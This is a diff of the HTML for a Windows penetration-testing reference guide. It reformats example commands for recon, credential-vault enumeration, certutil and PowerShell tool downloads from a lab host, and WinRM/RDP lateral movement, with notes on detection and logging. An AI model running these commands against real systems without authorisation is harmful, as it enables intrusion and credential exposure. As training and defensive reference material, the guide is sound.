-<li><strong>Example:</strong> <code>Test-NetConnection -ComputerName 10.0.0.20 -Port 5985</code> (HTTP) or <code>-Port 5986</code> (HTTPS)</li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Test-NetConnection</span> <span class="n">-ComputerName</span> <span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">20</span> <span class="n">-Port</span> <span class="n">5985</span>
+<span class="n">-Port</span> <span class="n">5986</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> WinRM enabled broadly across a network increases lateral-movement risk. Note whether the listener is on HTTPS (5986, encrypted) or plain HTTP (5985).</li>
 </ul>
 <h3 id="execution-policy-what-it-actually-is">Execution policy — what it actually is<a class="headerlink" href="#execution-policy-what-it-actually-is" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> <code>Get-ExecutionPolicy</code> shows PowerShell's current script-execution restriction level (<code>Restricted</code>, <code>AllSigned</code>, <code>RemoteSigned</code>, <code>Bypass</code>, etc.).</li>
-<li><strong>Example:</strong> <code>Get-ExecutionPolicy -List</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ExecutionPolicy</span> <span class="n">-List</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Execution policy is a safety rail against <em>accidental</em> script execution, <strong>not a security boundary</strong> — it is trivially overridden per-process with <code>powershell.exe -ExecutionPolicy Bypass</code> or by never invoking a <code>.ps1</code> file at all (reading script text straight into memory instead). Never report reliance on execution policy alone as <em>the</em> vulnerability — report it only when paired with something it actually unlocked.</li>
 </ul>
 <h3 id="amsi-and-etw-conceptual-awareness">AMSI and ETW — conceptual awareness<a class="headerlink" href="#amsi-and-etw-conceptual-awareness" title="Permanent link">&para;</a></h3>
@@ -2999,17 +3082,23 @@ exactly what the blue team needs to see.</p>
 </table>
 <h3 id="certutil-download"><code>certutil</code> download<a class="headerlink" href="#certutil-download" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>certutil -urlcache -split -f https://lab.local/tool.exe C:\Users\Public\tool.exe</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">certutil</span> <span class="n">-urlcache</span> <span class="n">-split</span> <span class="o">-f</span> <span class="n">https</span><span class="p">://</span><span class="n">lab</span><span class="p">.</span><span class="n">local</span><span class="p">/</span><span class="n">tool</span><span class="p">.</span><span class="n">exe</span> <span class="n">C</span><span class="p">:\</span><span class="n">Users</span><span class="p">\</span><span class="n">Public</span><span class="p">\</span><span class="n">tool</span><span class="p">.</span><span class="n">exe</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-urlcache -split -f</code> downloads a file. Many EDR tools alert on this specific flag combination because it has no common legitimate use outside certificate management.</li>
 </ul>
 <h3 id="powershell-download">PowerShell download<a class="headerlink" href="#powershell-download" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Invoke-WebRequest -Uri https://lab.local/tool.exe -OutFile C:\Users\Public\tool.exe</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Invoke-WebRequest</span> <span class="n">-Uri</span> <span class="n">https</span><span class="p">://</span><span class="n">lab</span><span class="p">.</span><span class="n">local</span><span class="p">/</span><span class="n">tool</span><span class="p">.</span><span class="n">exe</span> <span class="n">-OutFile</span> <span class="n">C</span><span class="p">:\</span><span class="n">Users</span><span class="p">\</span><span class="n">Public</span><span class="p">\</span><span class="n">tool</span><span class="p">.</span><span class="n">exe</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Built-in download cmdlet. Logged by PowerShell Script Block logging (Event ID 4104) — see the blue team guide's PowerShell logging section.</li>
 </ul>
 <h3 id="smb-copy">SMB copy<a class="headerlink" href="#smb-copy" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>copy \\fileserver\share\tool.exe C:\Users\Public\</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">copy </span><span class="p">\\</span><span class="n">fileserver</span><span class="p">\</span><span class="n">share</span><span class="p">\</span><span class="n">tool</span><span class="p">.</span><span class="n">exe</span> <span class="n">C</span><span class="p">:\</span><span class="n">Users</span><span class="p">\</span><span class="n">Public</span><span class="p">\</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Copies from a network share. Requires read permission on the share.</li>
 </ul>
 <h3 id="bitsadmin-transfer-awareness-lab-only-example"><code>bitsadmin</code> transfer (awareness, lab-only example)<a class="headerlink" href="#bitsadmin-transfer-awareness-lab-only-example" title="Permanent link">&para;</a></h3>
@@ -3037,13 +3126,18 @@ exactly what the blue team needs to see.</p>
 <h3 id="cmdkey-list"><code>cmdkey /list</code><a class="headerlink" href="#cmdkey-list" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists credentials Windows has saved for the current user (RDP targets, network shares, some apps).</li>
-<li><strong>Example:</strong> <code>cmdkey /list</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">cmdkey</span> <span class="p">/</span><span class="n">list</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> A saved RDP credential to a sensitive host is a reportable finding on its own. Never type real discovered passwords into your notes — describe the finding, redact the secret.</li>
 </ul>
 <h3 id="vaultcmd-credential-manager-vaults"><code>vaultcmd</code> (Credential Manager vaults)<a class="headerlink" href="#vaultcmd-credential-manager-vaults" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Enumerates Windows Credential Manager vaults and the credentials stored in a given vault.</li>
-<li><strong>Example:</strong> <code>vaultcmd /list</code> then <code>vaultcmd /listcreds:"Windows Credentials"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">vaultcmd</span> <span class="p">/</span><span class="n">list</span>
+<span class="n">vaultcmd</span> <span class="p">/</span><span class="n">listcreds</span><span class="p">:</span><span class="s2">"Windows Credentials"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Credential Manager backs browser-saved logins, some VPN clients, and mapped-drive credentials. Report the <em>existence and scope</em> of saved credentials, not their values.</li>
 </ul>
 <h3 id="where-credentials-typically-live-on-windows-map-it-dont-extract-it">Where credentials typically live on Windows (map it, don't extract it)<a class="headerlink" href="#where-credentials-typically-live-on-windows-map-it-dont-extract-it" title="Permanent link">&para;</a></h3>
@@ -3101,37 +3195,50 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Lists running processes with basic resource usage.</li>
 <li><strong>Use case:</strong> Fast situational awareness of what's running before digging into <code>Get-CimInstance Win32_Process</code> for full command lines (Section 4).</li>
-<li><strong>Example:</strong> <code>Get-Process | Sort-Object CPU -Descending | Select-Object -First 15 Name, Id, CPU, Path</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-Process</span> <span class="p">|</span> <span class="nb">Sort-Object</span> <span class="n">CPU</span> <span class="n">-Descending</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">-First</span> <span class="n">15</span> <span class="n">Name</span><span class="p">,</span> <span class="n">Id</span><span class="p">,</span> <span class="n">CPU</span><span class="p">,</span> <span class="n">Path</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>Sort-Object -Descending</code> surfaces the busiest processes first. <code>Path</code> shows the binary location — flag anything outside <code>System32</code>/<code>Program Files</code>.</li>
 </ul>
 <h3 id="get-service"><code>Get-Service</code><a class="headerlink" href="#get-service" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists Windows services and their running state.</li>
-<li><strong>Example:</strong> <code>Get-Service | Where-Object {$_.Status -eq 'Running'} | Select-Object Name, DisplayName, Status</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-Service</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span><span class="nv">$_</span><span class="p">.</span><span class="n">Status</span> <span class="o">-eq</span> <span class="s1">'Running'</span><span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span> <span class="n">DisplayName</span><span class="p">,</span> <span class="n">Status</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Cross-reference against <code>Get-CimInstance Win32_Service</code> (Section 4) when you also need the executable path — <code>Get-Service</code> alone doesn't show it.</li>
 </ul>
 <h3 id="get-nettcpconnection"><code>Get-NetTCPConnection</code><a class="headerlink" href="#get-nettcpconnection" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> PowerShell-native replacement for <code>netstat</code>, returning connection objects you can filter and pipe.</li>
-<li><strong>Example:</strong> <code>Get-NetTCPConnection -State Established | Select-Object LocalAddress, LocalPort, RemoteAddress, RemotePort, OwningProcess</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-NetTCPConnection</span> <span class="n">-State</span> <span class="n">Established</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">LocalAddress</span><span class="p">,</span> <span class="n">LocalPort</span><span class="p">,</span> <span class="n">RemoteAddress</span><span class="p">,</span> <span class="n">RemotePort</span><span class="p">,</span> <span class="n">OwningProcess</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Being objects (not text), the output pipes directly into <code>Get-Process -Id $_.OwningProcess</code> for one-liners that map ports straight to process names.</li>
 </ul>
 <h3 id="get-localuser-get-localgroupmember"><code>Get-LocalUser</code> / <code>Get-LocalGroupMember</code><a class="headerlink" href="#get-localuser-get-localgroupmember" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Native PowerShell equivalents of <code>net user</code> / <code>net localgroup</code>, returning structured objects.</li>
-<li><strong>Example:</strong> <code>Get-LocalUser | Select-Object Name, Enabled, PasswordRequired, LastLogon</code> and <code>Get-LocalGroupMember -Group "Remote Desktop Users"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-LocalUser</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span> <span class="n">Enabled</span><span class="p">,</span> <span class="n">PasswordRequired</span><span class="p">,</span> <span class="n">LastLogon</span>
+<span class="nb">Get-LocalGroupMember</span> <span class="n">-Group</span> <span class="s2">"Remote Desktop Users"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Enabled accounts with <code>PasswordRequired: False</code> or no recent <code>LastLogon</code> are worth flagging. Check every privileged local group, not just Administrators.</li>
 </ul>
 <h3 id="invoke-webrequest"><code>Invoke-WebRequest</code><a class="headerlink" href="#invoke-webrequest" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> PowerShell's built-in HTTP client — can download files or just query an API/web endpoint.</li>
-<li><strong>Example:</strong> <code>Invoke-WebRequest -Uri https://lab.local/api/status -UseBasicParsing | Select-Object -ExpandProperty Content</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Invoke-WebRequest</span> <span class="n">-Uri</span> <span class="n">https</span><span class="p">://</span><span class="n">lab</span><span class="p">.</span><span class="n">local</span><span class="p">/</span><span class="n">api</span><span class="p">/</span><span class="n">status</span> <span class="n">-UseBasicParsing</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">-ExpandProperty</span> <span class="n">Content</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-UseBasicParsing</code> avoids a dependency on Internet Explorer's DOM parser (not installed on Server Core). When used to fetch tools instead, this is logged by Script Block Logging (Event 4104) — expect it to be seen.</li>
 </ul>
 <h3 id="powershell-remoting-basics">PowerShell remoting basics<a class="headerlink" href="#powershell-remoting-basics" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> <code>Enter-PSSession</code> opens an interactive remote shell on one host; <code>Invoke-Command</code> (Section 7) runs a script block on one or many hosts non-interactively.</li>
-<li><strong>Example:</strong> <code>Enter-PSSession -ComputerName WS01 -Credential (Get-Credential)</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">WS01</span> <span class="n">-Credential</span> <span class="p">(</span><span class="nb">Get-Credential</span><span class="p">)</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Both ride on WinRM (ports 5985/5986). Every remoting session is independently logged on the target — see Event ID 4648 on the source host and the WinRM operational log on the target.</li>
 </ul>
 <h3 id="execution-policy-and-amsietw">Execution policy and AMSI/ETW<a class="headerlink" href="#execution-policy-and-amsietw" title="Permanent link">&para;</a></h3>
@@ -3144,19 +3251,25 @@ exactly what the blue team needs to see.</p>
 <h3 id="netsh-advfirewall-show-allprofiles"><code>netsh advfirewall show allprofiles</code><a class="headerlink" href="#netsh-advfirewall-show-allprofiles" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Classic (pre-PowerShell) way to show firewall profile state and default actions.</li>
-<li><strong>Example:</strong> <code>netsh advfirewall show allprofiles</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">netsh</span> <span class="n">advfirewall</span> <span class="n">show</span> <span class="n">allprofiles</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Useful on older systems or restricted shells where <code>Get-NetFirewallProfile</code> isn't available. Check <code>State</code> and the default <code>Inbound</code>/<code>Outbound</code> actions for each profile.</li>
 </ul>
 <h3 id="get-netfirewallprofile"><code>Get-NetFirewallProfile</code><a class="headerlink" href="#get-netfirewallprofile" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> PowerShell-native view of the three firewall profiles (Domain, Private, Public).</li>
-<li><strong>Example:</strong> <code>Get-NetFirewallProfile | Select-Object Name, Enabled, DefaultInboundAction, DefaultOutboundAction</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-NetFirewallProfile</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span> <span class="n">Enabled</span><span class="p">,</span> <span class="n">DefaultInboundAction</span><span class="p">,</span> <span class="n">DefaultOutboundAction</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> A profile with <code>Enabled: False</code> or <code>DefaultInboundAction: Allow</code> is a significant misconfiguration — report it with the profile name and the host's network context.</li>
 </ul>
 <h3 id="rdp-exposure-check">RDP exposure check<a class="headerlink" href="#rdp-exposure-check" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Confirms whether RDP (3389) is reachable from your current vantage point.</li>
-<li><strong>Example:</strong> <code>Test-NetConnection -ComputerName 10.0.0.20 -Port 3389 -InformationLevel Detailed</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Test-NetConnection</span> <span class="n">-ComputerName</span> <span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">20</span> <span class="n">-Port</span> <span class="n">3389</span> <span class="n">-InformationLevel</span> <span class="n">Detailed</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-InformationLevel Detailed</code> adds route/interface info that helps explain <em>why</em> a host is or isn't reachable. RDP reachable from outside the intended network segment is a high-severity finding.</li>
 </ul>
 <hr />
@@ -3164,13 +3277,17 @@ exactly what the blue team needs to see.</p>
 <h3 id="wmic-qfe-list"><code>wmic qfe list</code><a class="headerlink" href="#wmic-qfe-list" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists installed hotfixes (patches) via WMI's legacy command-line interface.</li>
-<li><strong>Example:</strong> <code>wmic qfe list brief /format:table</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">wmic</span> <span class="n">qfe</span> <span class="n">list</span> <span class="n">brief</span> <span class="p">/</span><span class="n">format</span><span class="p">:</span><span class="n">table</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>wmic</code> is deprecated on newer Windows builds but still present on many estates. Cross-reference <code>HotFixID</code> values against known CVEs for the host's OS build.</li>
 </ul>
 <h3 id="get-hotfix"><code>Get-HotFix</code><a class="headerlink" href="#get-hotfix" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> PowerShell-native equivalent of <code>wmic qfe</code>.</li>
-<li><strong>Example:</strong> <code>Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID, Description, InstalledOn</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-HotFix</span> <span class="p">|</span> <span class="nb">Sort-Object</span> <span class="n">InstalledOn</span> <span class="n">-Descending</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">-First</span> <span class="n">20</span> <span class="n">HotFixID</span><span class="p">,</span> <span class="n">Description</span><span class="p">,</span> <span class="n">InstalledOn</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Sorting by <code>InstalledOn</code> descending quickly shows how long it's been since the host was last patched — a long gap is itself a finding, even before matching specific CVEs.</li>
 </ul>
 <h3 id="matching-os-build-to-missing-patches">Matching OS build to missing patches<a class="headerlink" href="#matching-os-build-to-missing-patches" title="Permanent link">&para;</a></h3>
@@ -3185,19 +3302,25 @@ exactly what the blue team needs to see.</p>
 <h3 id="wmic-quick-queries"><code>wmic</code> quick queries<a class="headerlink" href="#wmic-quick-queries" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Legacy command-line WMI client, still present on most hosts for now.</li>
-<li><strong>Example:</strong> <code>wmic process get Name,ProcessId,ParentProcessId,CommandLine /format:csv</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">wmic</span> <span class="k">process</span> <span class="n">get</span> <span class="n">Name</span><span class="p">,</span><span class="n">ProcessId</span><span class="p">,</span><span class="n">ParentProcessId</span><span class="p">,</span><span class="n">CommandLine</span> <span class="p">/</span><span class="n">format</span><span class="p">:</span><span class="n">csv</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>/format:csv</code> makes the output easy to pipe into a parser or spreadsheet. <code>wmic</code> is deprecated — prefer <code>Get-CimInstance</code> where it's available.</li>
 </ul>
 <h3 id="get-wmiobject-vs-get-ciminstance"><code>Get-WmiObject</code> vs <code>Get-CimInstance</code><a class="headerlink" href="#get-wmiobject-vs-get-ciminstance" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Both query WMI classes; <code>Get-CimInstance</code> is the newer cmdlet (uses WSMAN/CIM, works more cleanly over PowerShell remoting) and is the preferred choice today.</li>
-<li><strong>Example:</strong> <code>Get-CimInstance -ClassName Win32_OperatingSystem | Select-Object Caption, Version, OSArchitecture, LastBootUpTime</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-CimInstance</span> <span class="n">-ClassName</span> <span class="n">Win32_OperatingSystem</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Caption</span><span class="p">,</span> <span class="n">Version</span><span class="p">,</span> <span class="n">OSArchitecture</span><span class="p">,</span> <span class="n">LastBootUpTime</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>LastBootUpTime</code> tells you uptime — a host that hasn't rebooted in months may be missing patches that require a restart to apply.</li>
 </ul>
 <h3 id="common-recon-classes">Common recon classes<a class="headerlink" href="#common-recon-classes" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> A handful of WMI classes cover most recon needs: <code>Win32_ComputerSystem</code> (domain, model), <code>Win32_LogicalDisk</code> (drives/free space), <code>Win32_NetworkAdapterConfiguration</code> (detailed IP config), <code>Win32_UserAccount</code> (local/domain accounts visible to WMI).</li>
-<li><strong>Example:</strong> <code>Get-CimInstance Win32_NetworkAdapterConfiguration -Filter "IPEnabled=True" | Select-Object Description, IPAddress, DefaultIPGateway</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-CimInstance</span> <span class="n">Win32_NetworkAdapterConfiguration</span> <span class="n">-Filter</span> <span class="s2">"IPEnabled=True"</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Description</span><span class="p">,</span> <span class="n">IPAddress</span><span class="p">,</span> <span class="n">DefaultIPGateway</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-Filter</code> runs server-side (faster than piping to <code>Where-Object</code> for large result sets). Useful for quickly mapping every active interface on a multi-homed host.</li>
 </ul>
 <hr />
@@ -3215,21 +3338,27 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Tests whether the two most common remote-administration protocols are reachable on a target, in a single script.</li>
 <li><strong>Use case:</strong> Early in lateral-movement planning, before deciding whether to pursue RDP (interactive) or WinRM (scriptable) access.</li>
-<li><strong>Example:</strong> <code>'3389','5985','5986' | ForEach-Object { Test-NetConnection -ComputerName 10.0.0.20 -Port $_ } | Select-Object ComputerName, RemotePort, TcpTestSucceeded</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="s1">'3389'</span><span class="p">,</span><span class="s1">'5985'</span><span class="p">,</span><span class="s1">'5986'</span> <span class="p">|</span> <span class="k">ForEach</span><span class="n">-Object</span> <span class="p">{</span> <span class="nb">Test-NetConnection</span> <span class="n">-ComputerName</span> <span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">20</span> <span class="n">-Port</span> <span class="nv">$_</span> <span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">ComputerName</span><span class="p">,</span> <span class="n">RemotePort</span><span class="p">,</span> <span class="n">TcpTestSucceeded</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Looping over ports in one command gives a quick side-by-side view of what's open, instead of three separate manual checks (see also the individual port checks in Section 7 and Section 11).</li>
 </ul>
 <h3 id="mstsc-remote-desktop-connection-client-basics"><code>mstsc</code> (Remote Desktop Connection client) - basics<a class="headerlink" href="#mstsc-remote-desktop-connection-client-basics" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Launches the built-in graphical RDP client to open an interactive desktop session.</li>
 <li><strong>Use case:</strong> Once RDP is confirmed reachable (and you have valid credentials in scope), use it to validate access and see what it grants.</li>
-<li><strong>Example:</strong> <code>mstsc /v:10.0.0.20</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">mstsc</span> <span class="p">/</span><span class="n">v</span><span class="p">:</span><span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">20</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>/v:</code> specifies the target. Add <code>/admin</code> to request the console session, or <code>/multimon</code> for multi-monitor. RDP logons are logged on the target as Event ID 4624 with Logon Type 10 - see the <a href="../windows-blue-team/">blue team guide</a>.</li>
 </ul>
 <h3 id="enter-pssession-with-valid-credentials-winrm-abuse-awareness"><code>Enter-PSSession</code> with valid credentials (WinRM abuse awareness)<a class="headerlink" href="#enter-pssession-with-valid-credentials-winrm-abuse-awareness" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Opens an interactive PowerShell session on a remote host over WinRM, authenticating with a supplied credential.</li>
 <li><strong>Use case:</strong> Demonstrating that captured or discovered credentials grant remote code execution, once WinRM reachability is confirmed.</li>
-<li><strong>Example:</strong> <code>Enter-PSSession -ComputerName WS01 -Credential (Get-Credential lab\labadmin)</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">WS01</span> <span class="n">-Credential</span> <span class="p">(</span><span class="nb">Get-Credential</span> <span class="n">lab</span><span class="p">\</span><span class="n">labadmin</span><span class="p">)</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Requires the account to be a local admin (or explicitly granted WinRM access) on the target by default. Every session is logged - see Section 7 and the blue team guide's event-ID table.</li>
 </ul>
 <h3 id="network-level-authentication-nla-concept">Network Level Authentication (NLA) - concept<a class="headerlink" href="#network-level-authentication-nla-concept" title="Permanent link">&para;</a></h3>
@@ -3256,7 +3385,9 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Lists the Kerberos tickets currently cached in your own logon session.</li>
 <li><strong>Use case:</strong> A legitimate, everyday diagnostic - confirming which service tickets you already hold, or troubleshooting a Kerberos authentication failure. Not an attack tool by itself.</li>
-<li><strong>Example:</strong> <code>klist</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">klist</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Shows ticket-granting tickets (TGTs) and service tickets with their encryption type and expiry. Attackers and admins both run this; it's the <em>requesting</em> of new tickets for cracking (Kerberoasting/AS-REP Roasting above) that is the actual technique, not viewing what you already have.</li>
 </ul>
 <hr />
@@ -3273,14 +3404,18 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Shows a summary of Group Policy Objects (GPOs) applied to the current computer and user, plus the security groups used to evaluate them.</li>
 <li><strong>Use case:</strong> Fast way to see what policy restrictions (or gaps) apply without needing RSAT or domain admin rights.</li>
-<li><strong>Example:</strong> <code>gpresult /r</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">gpresult</span> <span class="p">/</span><span class="nb">r</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Compare the applied GPOs against what you'd expect for this machine's OU - a workstation missing expected hardening GPOs, or unexpectedly receiving a privileged GPO, is worth noting.</li>
 </ul>
 <h3 id="get-gpresultantsetofpolicy-detailed-rsop-report"><code>Get-GPResultantSetOfPolicy</code> (detailed RSoP report)<a class="headerlink" href="#get-gpresultantsetofpolicy-detailed-rsop-report" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Generates a full Resultant Set of Policy (RSoP) report as an HTML file, covering every policy setting applied, not just the summary <code>gpresult /r</code> gives.</li>
 <li><strong>Use case:</strong> Digging into <em>which</em> specific GPO set a setting you care about (e.g. a password policy or a Restricted Groups rule) when <code>gpresult /r</code> isn't detailed enough.</li>
-<li><strong>Example:</strong> <code>Get-GPResultantSetOfPolicy -ReportType Html -Path C:\Users\Public\rsop.html</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-GPResultantSetOfPolicy</span> <span class="n">-ReportType</span> <span class="n">Html</span> <span class="n">-Path</span> <span class="n">C</span><span class="p">:\</span><span class="n">Users</span><span class="p">\</span><span class="n">Public</span><span class="p">\</span><span class="n">rsop</span><span class="p">.</span><span class="n">html</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Requires the GroupPolicy module (part of RSAT). Open the HTML report in a browser; it's organized by policy category and shows the winning GPO for each setting - useful for explaining <em>why</em> a setting is what it is.</li>
 </ul>
 <h3 id="laps-concept-what-it-is-and-why-it-matters-for-recon">LAPS concept - what it is and why it matters for recon<a class="headerlink" href="#laps-concept-what-it-is-and-why-it-matters-for-recon" title="Permanent link">&para;</a></h3>
@@ -3295,21 +3430,27 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Lists only the non-default (non-administrative) SMB shares on a host - filtering out <code>C$</code>, <code>ADMIN$</code>, <code>IPC$</code> and similar built-ins.</li>
 <li><strong>Use case:</strong> Cuts straight to the shares someone actually created on purpose, which is where interesting or misconfigured data tends to live.</li>
-<li><strong>Example:</strong> <code>Get-SmbShare -Special $false | Select-Object Name, Path, Description</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-SmbShare</span> <span class="n">-Special</span> <span class="nv">$false</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span> <span class="n">Path</span><span class="p">,</span> <span class="n">Description</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-Special $false</code> excludes shares Windows creates automatically. Follow up with <code>Get-SmbShareAccess -Name &lt;share&gt;</code> to see which security principals have what access on each one.</li>
 </ul>
 <h3 id="net-view-target-classic-share-listing"><code>net view \\target</code> (classic share listing)<a class="headerlink" href="#net-view-target-classic-share-listing" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists the shares a remote host is advertising, using the older <code>net</code> command - works even on very old systems or when PowerShell remoting cmdlets aren't available.</li>
 <li><strong>Use case:</strong> Quick first look at a newly discovered host before deciding whether it's worth deeper enumeration.</li>
-<li><strong>Example:</strong> <code>net view \\10.0.0.15</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="n">view</span> <span class="p">\\</span><span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">15</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Only shows shares the target allows to be enumerated anonymously or with your current credentials - a host can still have hidden (<code>$</code>-suffixed) or access-restricted shares that won't appear here.</li>
 </ul>
 <h3 id="hunting-for-interesting-shares-across-many-hosts">Hunting for interesting shares across many hosts<a class="headerlink" href="#hunting-for-interesting-shares-across-many-hosts" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Combines share listing with a permission-aware filter, to find shares worth manually reviewing instead of checking every host one by one.</li>
 <li><strong>Use case:</strong> On a network with dozens or hundreds of hosts, manually browsing every share doesn't scale - look for permissions that stand out first.</li>
